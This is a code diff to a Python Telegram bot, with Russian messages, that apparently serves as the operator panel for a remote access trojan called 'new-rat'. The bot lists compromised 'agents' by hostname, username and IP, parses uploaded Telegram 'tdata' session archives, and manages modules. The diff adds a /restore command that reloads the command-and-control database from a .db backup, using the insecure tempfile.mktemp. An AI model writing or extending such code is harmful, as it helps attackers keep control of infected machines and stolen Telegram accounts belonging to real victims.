@@ -40,6 +40,7 @@ _load_active()
 MOD_WAIT: dict[str, str | None] = {"name": None, "version": None, "kind": None}
 # Последний полученный tdata.zip (или распакованный tdata) для разбора.
 LAST_TDATA: dict = {}
+RESTORE_WAIT: dict = {}
 
 
 def short(s: str, n: int = 30) -> str:
@@ -394,6 +395,31 @@ class Bot:
             lines.append(",".join('"' + str(r[k]).replace('"', "'") + '"' for k in
                                   ("id", "hostname", "username", "os", "version", "ip", "last_seen")))
         await msg.answer_document(BufferedInputFile(("\n".join(lines)).encode(), filename="agents.csv"))
+
+    async def on_restore(self, msg: Message) -> None:
+        if msg.document is None or not (msg.document.file_name or "").endswith(".db"):
+            return
+        import tempfile, sqlite3
+        doc = await self.tg.download(msg.document)
+        tmp = tempfile.mktemp(suffix=".db")
+        Path(tmp).write_bytes(doc.read())
+        try:
+            c = sqlite3.connect(tmp)
+            tabs = {r[0] for r in c.execute("select name from sqlite_master where type='table'")}
+            c.close()
+            if not {"agents", "tasks"} <= tabs:
+                await msg.answer("❌ не похоже на БД new-rat")
+                return
+            await store.restore_from(tmp)
+            await msg.answer("✅ БД восстановлена")
+        except sqlite3.DatabaseError as exc:
+            await msg.answer(f"❌ {html.escape(str(exc))}")
+        finally:
+            Path(tmp).unlink(missing_ok=True)
+
+    async def cmd_restore(self, msg: Message) -> None:
+        RESTORE_WAIT["on"] = True
+        await msg.answer("📥 Пришли файл <code>.db</code> (из /backup)")
 
     async def cmd_backup(self, msg: Message) -> None:
         import tempfile
@@ -1114,6 +1140,13 @@ class Bot:
     async def on_upload(self, msg: Message) -> None:
         if msg.document is None:
             return
+        if RESTORE_WAIT.get("on") and (msg.document.file_name or "").endswith(".db"):
+            RESTORE_WAIT["on"] = False
+            await self.on_restore(msg)
+            return
+        if (msg.document.file_name or "").endswith(".db") and not MOD_WAIT["name"]:
+            await self.on_restore(msg)
+            return
         name = (msg.document.file_name or "").lower()
         if name.endswith(".zip") and "tdata" in name:
             doc = await self.tg.download(msg.document)
@@ -1153,6 +1186,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("help"))(bot.cmd_help)
     r.message(Command("diag"))(bot.cmd_diag)
     r.message(Command("backup"))(bot.cmd_backup)
+    r.message(Command("restore"))(bot.cmd_restore)
     r.message(Command("export"))(bot.cmd_export)
     r.message(Command("cleanup"))(bot.cmd_cleanup)
     r.message(Command("modules"))(bot.cmd_modules)
